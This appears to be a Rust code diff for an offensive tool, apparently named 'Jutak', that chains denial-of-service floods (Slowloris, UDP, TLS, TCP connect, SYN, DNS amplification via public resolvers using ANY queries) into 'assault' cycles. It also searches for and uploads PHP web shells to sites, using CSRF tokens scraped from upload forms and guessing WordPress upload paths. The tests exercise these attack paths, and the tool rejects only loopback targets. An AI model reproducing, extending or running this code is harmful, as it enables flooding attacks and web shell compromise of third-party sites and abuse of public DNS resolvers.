+        AttackMode::Slowloris => AttackOptions {
+            connections: Some(concurrency.clamp(8, MAX_WORKERS)),
+            ..AttackOptions::default()
+        },
+        AttackMode::UdpFlood => AttackOptions {
+            payload_bytes: Some(1_200),
+            random_ports: Some(true),
+            ..AttackOptions::default()
+        },
+        AttackMode::DnsAmplification => AttackOptions {
+            resolvers: Some(vec![
+                "1.1.1.1".into(),
+                "8.8.8.8".into(),
+                "9.9.9.9".into(),
+                "208.67.222.222".into(),
+            ]),
+            qtype: Some(255),
+            ..AttackOptions::default()
+        },
+        _ => AttackOptions::default(),
+    }
+}
+
+fn accumulate_batch_results(
+    batch: Vec<AttackRunResponse>,
+    sent: &mut u64,
+    bytes_sent: &mut u64,
+    bytes_received: &mut u64,
+    errors: &mut u64,
+    status_counts: &mut BTreeMap<String, u64>,
+    stage_failures: &mut Vec<AssaultStageFailure>,
+) {
+    for result in batch {
+        *sent += result.sent;
+        *bytes_sent += result.bytes_sent;
+        *bytes_received += result.bytes_received;
+        *errors += result.errors;
+        for (status, count) in result.status_counts {
+            *status_counts.entry(status).or_insert(0) += count;
+        }
+        if !result.ok && stage_failures.len() < 24 {
+            let reason = result.error.clone().unwrap_or_else(|| {
+                if result.notes.is_empty() {
+                    format!("{} vektor gagal ({} error)", result.mode, result.errors)
+                } else {
+                    result.notes.join(" · ")
+                }
+            });
+            stage_failures.push(AssaultStageFailure {
+                stage: result.mode.clone(),
+                reason,
+            });
+        }
+    }
+}
+
+fn assault_failed(
+    url: &str,
+    cycles: usize,
+    kind: String,
+    message: String,
+    started: Instant,
+) -> AttackAssaultResponse {
+    AttackAssaultResponse {
+        ok: false,
+        url: url.to_string(),
+        status: "invalid".into(),
+        target_ip: None,
+        target_port: 0,
+        cycles_run: 0,
+        cycles_requested: cycles,
+        vectors: 0,
+        duration_ms: started.elapsed().as_millis() as u64,
+        sent: 0,
+        bytes_sent: 0,
+        bytes_received: 0,
+        errors: 0,
+        status_counts: BTreeMap::new(),
+        findings: Vec::new(),
+        shells: Vec::new(),
+        stage_failures: Vec::new(),
+        notes: vec![message.clone()],
+        last_status: None,
+        last_error: Some(message),
+        error: Some(kind),
+    }
 }
 
 fn failed(
@@ -1716,7 +2440,10 @@ async fn tcp_connect_flood(
                         let request = format!(
                             "GET /?_jutak={seq} HTTP/1.1\r\nHost: {ip}\r\nUser-Agent: JutakConnect/1.0\r\nAccept: */*\r\nConnection: close\r\n\r\n"
                         );
-                        if stream.write_all(request.as_bytes()).await.is_ok() {
+                        if matches!(
+                            tokio::time::timeout(timeout, stream.write_all(request.as_bytes())).await,
+                            Ok(Ok(()))
+                        ) {
                             m.sent.fetch_add(1, Ordering::Relaxed);
                             m.bytes_sent
                                 .fetch_add(request.len() as u64, Ordering::Relaxed);
@@ -1792,10 +2519,16 @@ async fn tls_flood(
                 match tokio::time::timeout(timeout, connector.connect(server_name, tcp)).await {
                     Ok(Ok(mut stream)) => {
                         let request = b"GET / HTTP/1.1\r\nConnection: close\r\n\r\n";
-                        let _ = stream.write_all(request).await;
-                        m.sent.fetch_add(1, Ordering::Relaxed);
-                        m.bytes_sent
-                            .fetch_add(request.len() as u64, Ordering::Relaxed);
+                        if matches!(
+                            tokio::time::timeout(timeout, stream.write_all(request)).await,
+                            Ok(Ok(()))
+                        ) {
+                            m.sent.fetch_add(1, Ordering::Relaxed);
+                            m.bytes_sent
+                                .fetch_add(request.len() as u64, Ordering::Relaxed);
+                        } else {
+                            m.errors.fetch_add(1, Ordering::Relaxed);
+                        }
                     }
                     _ => {
                         m.errors.fetch_add(1, Ordering::Relaxed);
@@ -2051,5 +2784,129 @@ mod tests {
         let body = r#"<a href="https://cdn.example.net/x/jutak_shell.php">ok</a>"#;
         let found = find_uploaded_path(body, "jutak_shell.php", &base).unwrap();
         assert_eq!(found.as_str(), "https://cdn.example.net/x/jutak_shell.php");
+    }
+
+    #[test]
+    fn hidden_fields_are_collected_for_csrf_capable_uploads() {
+        let html = r#"<form action="/upload.php" method="post">
+            <input type="hidden" name="csrfToken" value="AbC123">
+            <input type='hidden' name='folder' value='media'>
+            <input name="photo" type="file">
+        </form>"#;
+        let fields = extract_hidden_fields(html);
+        assert_eq!(fields.len(), 2);
+        assert_eq!(
+            fields[0],
+            ("csrfToken".to_string(), "AbC123".to_string())
+        );
+        assert_eq!(fields[1], ("folder".to_string(), "media".to_string()));
+        assert_eq!(extract_file_input_names(html), vec!["photo".to_string()]);
+    }
+
+    #[test]
+    fn multipart_body_includes_extra_fields() {
+        let body = multipart_file_body_with_fields(
+            "file",
+            "shell.php",
+            b"<?php ?>",
+            "image/png",
+            &[("csrf_token".to_string(), "abc123".to_string())],
+        );
+        let text = String::from_utf8(body).unwrap();
+        assert!(text.contains("name=\"csrf_token\""));
+        assert!(text.contains("abc123"));
+        assert!(text.contains("filename=\"shell.php\""));
+    }
+
+    #[test]
+    fn all_form_actions_are_resolved_and_deduped() {
+        let base = Url::parse("https://example.com/dir/page").unwrap();
+        let html = r#"
+            <form action="/upload.php"></form>
+            <form action="https://example.com/upload.php"></form>
+            <form action="/api/upload"></form>
+        "#;
+        let actions = extract_form_actions(html, &base);
+        assert_eq!(actions.len(), 2);
+        assert_eq!(actions[0].as_str(), "https://example.com/upload.php");
+        assert_eq!(actions[1].as_str(), "https://example.com/api/upload");
+    }
+
+    #[test]
+    fn assault_modes_follow_raw_and_https_flags() {
+        let plain = assault_modes(false, false);
+        assert!(plain.contains(&AttackMode::HttpGetFlood));
+        assert!(!plain.contains(&AttackMode::TlsFlood));
+        assert!(!plain.contains(&AttackMode::SynFlood));
+
+        let full = assault_modes(true, true);
+        assert!(full.contains(&AttackMode::TlsFlood));
+        assert!(full.contains(&AttackMode::SynFlood));
+        assert!(full.contains(&AttackMode::DnsAmplification));
+    }
+
+    #[test]
+    fn assault_hold_modes_include_tls_only_for_https() {
+        let http = assault_hold_modes(false);
+        assert!(http.contains(&AttackMode::HttpGetFlood));
+        assert!(http.contains(&AttackMode::Slowloris));
+        assert!(!http.contains(&AttackMode::TlsFlood));
+
+        let https = assault_hold_modes(true);
+        assert!(https.contains(&AttackMode::TlsFlood));
+    }
+
+    #[test]
+    fn assault_options_configure_slowloris_udp_and_dns() {
+        let slow = assault_options(AttackMode::Slowloris, 4);
+        assert_eq!(slow.connections, Some(8));
+
+        let udp = assault_options(AttackMode::UdpFlood, 32);
+        assert_eq!(udp.payload_bytes, Some(1_200));
+        assert_eq!(udp.random_ports, Some(true));
+
+        let dns = assault_options(AttackMode::DnsAmplification, 32);
+        assert_eq!(dns.qtype, Some(255));
+        assert_eq!(dns.resolvers.as_ref().map(Vec::len), Some(4));
+    }
+
+    #[tokio::test]
+    async fn assault_rejects_invalid_and_loopback_urls() {
+        let engine = FloodEngine::new().unwrap();
+        let response = engine
+            .assault(AttackAssaultRequest {
+                url: "http://127.0.0.1:8080/".into(),
+                cycles: Some(2),
+                stage_ms: Some(1_000),
+                concurrency: Some(4),
+                timeout_ms: Some(1_000),
+                include_raw: false,
+                shell_hunt: false,
+                hold_ms: Some(0),
+                budget_ms: Some(30_000),
+            })
+            .await;
+        assert!(!response.ok);
+        assert_eq!(response.status, "invalid");
+        assert_eq!(response.cycles_run, 0);
+        assert_eq!(response.cycles_requested, 2);
+        assert!(response.error.is_some());
+    }
+
+    #[test]
+    fn shell_directory_candidates_include_wordpress_dates() {
+        let base = Url::parse("https://example.com/").unwrap();
+        let names = vec!["jutak.php".to_string()];
+        let candidates = shell_dir_candidates(&base, &names, true);
+        assert!(
+            candidates
+                .iter()
+                .any(|url| url.as_str() == "https://example.com/wp-content/uploads/2026/jutak.php")
+        );
+        assert!(
+            candidates
+                .iter()
+                .any(|url| url.as_str() == "https://example.com/uploads/jutak.php")
+        );
     }
 }
